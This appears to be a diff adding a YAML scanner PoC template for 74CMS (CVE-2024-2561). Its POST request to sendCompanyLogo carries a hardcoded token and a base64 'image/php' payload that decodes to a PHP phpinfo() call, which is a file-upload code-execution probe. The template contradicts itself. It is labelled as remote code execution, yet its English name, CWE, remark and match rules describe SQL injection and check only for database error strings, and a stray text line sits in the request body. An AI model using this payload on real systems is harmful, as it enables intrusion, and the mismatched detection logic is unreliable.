@@ -1,0 +1,89 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0836
+CVEId: CVE-2024-2561
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: /v1_0/company/index/sendCompanyLogo
+    Headers: |-
+      user-token: eyJ0eXAiOiJKV1QiLCJhbGciOiJIUzI1NiJ9.eyJpYXQiOjE3MDk4MTY4MDcsImV4cCI6MTc0MTAyODgwNywiaW5mbyI6eyJ1aWQiOjEsInV0eXBlIjoxLCJtb2JpbGUiOiIxNTIxMjM0NTY3OCJ9fQ.8MYJ6e8qOGCR6s3pTIlFLsWFgAhC4f-F8XH_VNaC5BQ
+      Cookie: qscms_visitor=%7B%22utype%22%3A1%2C%22mobile%22%3A%2215212345678%22%2C%22token%22%3A%22eyJ0eXAiOiJKV1QiLCJhbGciOiJIUzI1NiJ9.eyJpYXQiOjE3MDk4MTY4MDcsImV4cCI6MTc0MTAyODgwNywiaW5mbyI6eyJ1aWQiOjEsInV0eXBlIjoxLCJtb2JpbGUiOiIxNTIxMjM0NTY3OCJ9fQ.8MYJ6e8qOGCR6s3pTIlFLsWFgAhC4f-F8XH_VNaC5BQ%22%7D
+      Content-Type: application/x-www-form-urlencoded
+    PostData: |-
+      imgBase64=data:image/php;base64,PD9waHAgcGhwaW5mbygpOw==
+
+      直接访问
+    AdditionalParams: ""
+    Remark: 探测请求：注入向量触发数据库报错
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      XPATH syntax error
+      You have an error in your SQL syntax
+      SQL syntax
+      MySQLSyntaxErrorException
+      com.mysql.jdbc.exceptions
+      MariaDB
+      Unclosed quotation mark
+      quoted string not properly terminated
+      Microsoft OLE DB Provider for SQL Server
+      ODBC SQL Server Driver
+      ORA-01756
+      ORA-00933
+      ORA-00936
+      java.sql.SQLException
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 70
+Author: TestSecScan
+CweId: CWE-89
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - all
+Tags:
+  - rce
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 74CMS人才系统存在RCE CVE-2024-2561
+    Description: |-
+      74CMS人才系统存在RCE CVE-2024-2561，漏洞地址存在与sendCompanyLogo文件中/controller/company/Index.php#sendCompanyLogo的组件Company Logo Handler。经修改后的参数:imgBase64恶意代码输入可导致rce。
+      注入向量触发数据库报错，响应命中任一数据库错误特征即判定；只触发报错。
+      自定义错误页/统一异常处理会漏报；特征串误现于正常页面时可能误报，命中后建议复核。
+    Solution: 使用参数化查询/预编译语句；对输入做类型与格式校验；数据库账号最小权限；升级官方修复版本。
+    AffectedProducts: CVE漏洞
+  en:
+    Name: 74CMSRCE SQL Injection (Error Signature)
+    Description: |-
+      Injects a vector that triggers a database error; any database-error signature in the response confirms it. Error probing only.
+      Misses behind custom error pages or unified exception handling; review after a hit.
+    Solution: Use parameterized queries/prepared statements; validate input types; least-privilege DB accounts; upgrade to the official fixed version.
+    AffectedProducts: 74CMSRCE
+PocType: yaml
+AddTime: 2026-09-29T00:00:00+08:00
+References: https://nvd.nist.gov/vuln/detail/CVE-2024-2561
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
